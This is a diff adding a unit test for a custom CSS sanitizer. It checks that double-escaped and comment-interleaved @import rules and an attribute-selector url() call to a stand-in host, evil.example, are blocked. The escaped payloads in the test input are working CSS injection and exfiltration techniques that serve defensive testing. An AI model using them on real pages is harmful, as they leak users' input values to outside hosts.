@@ -311,6 +311,20 @@ test("Custom CSS sanitizer blocks @import, external url(), javascript:, expressi
   assert.equal(oversizedResult.ok, false);
   assert.equal(oversizedResult.css, "");
   assert.equal(oversizedResult.violations[0]?.code, "size-limit");
+
+  // Double-escaped and comment-interleaved CSS escapes must decode to a fixed point (S1)
+  const doubleEscaped = sanitizeCustomCss(`
+    @\\5c 69mport "https://evil.example/x.css";
+    @\\5c /*x*/69mport "https://evil.example/y.css";
+    input[value^="a"]{background:\\5c 75rl(https://evil.example/?a)}
+    .ok { color: #22c55e; }
+  `);
+  assert.equal(doubleEscaped.ok, false);
+  assert.doesNotMatch(doubleEscaped.css, /@import|\\69|evil\.example|\\75/i);
+  assert.ok(doubleEscaped.css.includes("color: #22c55e"));
+  const doubleCodes = new Set(doubleEscaped.violations.map((v: { code: string }) => v.code));
+  assert.ok(doubleCodes.has("at-import"));
+  assert.ok(doubleCodes.has("external-url"));
 });
 
 test("applyThemePreferences applies typography, density, per-Bot accent tint, wallpaper, imported vars, and custom CSS cleanly", () => {
